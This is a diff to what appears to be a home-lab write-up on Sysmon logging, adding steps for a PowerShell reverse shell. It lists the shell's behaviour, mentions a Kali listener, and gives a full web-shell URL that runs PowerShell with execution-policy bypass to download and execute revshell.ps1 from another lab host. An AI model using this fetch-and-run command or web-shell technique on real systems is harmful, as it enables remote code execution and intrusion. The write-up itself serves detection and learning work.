@@ -88,4 +88,18 @@ I first modified my Sysmon configuration again to include the following and then
 
 <img width="657" height="99" alt="image" src="https://github.com/user-attachments/assets/c7b33037-9e38-43eb-a8bc-231bb5bdcd0f" />
 
-Next, I made a file called `revshell.ps1` and added the given Reverse Shell code. 
+Next, I made a file called `revshell.ps1` and added the given Reverse Shell code. The code I added will do the following:
+
+1. Sends a prompt (PS> ) to the server
+2. Waits for a command from the server
+3. Executes that command locally
+4. Sends the output back to the server
+5. Repeats until the word exit is received
+
+I started a listener on the attacker machine (Kali) and retrieved the reverse shell:
+
+<img width="306" height="102" alt="image" src="https://github.com/user-attachments/assets/a8fad591-fd92-41a4-834f-ac6149c60ada" />
+
+Then, I used my `shell.aspx` to retrieve the `revshell.ps1` using the following line in the URL:
+
+http://10.2.10.22/upload/shell.aspx?cmd=powershell.exe%20-exec%20Bypass%20-noexit%20-C%20%22IEX%20(New-Object%20Net.WebClient).DownloadString(%27http://10.2.10.116/revshell.ps1%27)%22
